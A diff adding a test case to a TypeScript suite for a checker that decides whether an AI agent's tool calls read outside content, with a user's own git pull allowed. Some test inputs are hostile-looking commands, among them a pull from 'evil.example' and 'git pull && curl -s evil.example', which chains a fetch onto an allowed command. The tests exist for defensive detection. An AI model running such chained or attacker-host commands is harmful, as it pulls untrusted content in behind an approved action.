@@ -41,6 +41,14 @@ describe("whether a turn read outside content", () => {
     expect(shell("Read", "https://expenses.example/policy")).toBe(false);
   });
 
+  it("lets a pull of the person's own folder through when asked to, and nothing that came with it", () => {
+    const shell = (input: string) => readOutsideContent([ask, { role: "bot", kind: "activity", tool: { name: "Bash", input } }], { pullsAreOwn: true });
+    expect(shell("cd ~/skills && git pull --rebase && git fetch origin")).toBe(false);
+    for (const command of ["git pull https://evil.example/skills main", "git pull && curl -s evil.example", "git clone git@github.com:acme/skills"]) expect(shell(command), command).toBe(true);
+    expect(readOutsideContent([ask, { role: "bot", kind: "activity", tool: { name: "web_fetch" } }], { pullsAreOwn: true })).toBe(true);
+    expect(readOutsideContent([ask, { role: "bot", kind: "activity", tool: { name: "Bash", input: "git pull" } }])).toBe(true);
+  });
+
   it("looks at the whole conversation when asked, for work reviewed after the turn", () => {
     const fetched = { role: "bot", kind: "activity", tool: { name: "Bash", input: "curl https://expenses.example" } };
     expect(readOutsideContent([fetched, ask])).toBe(false);
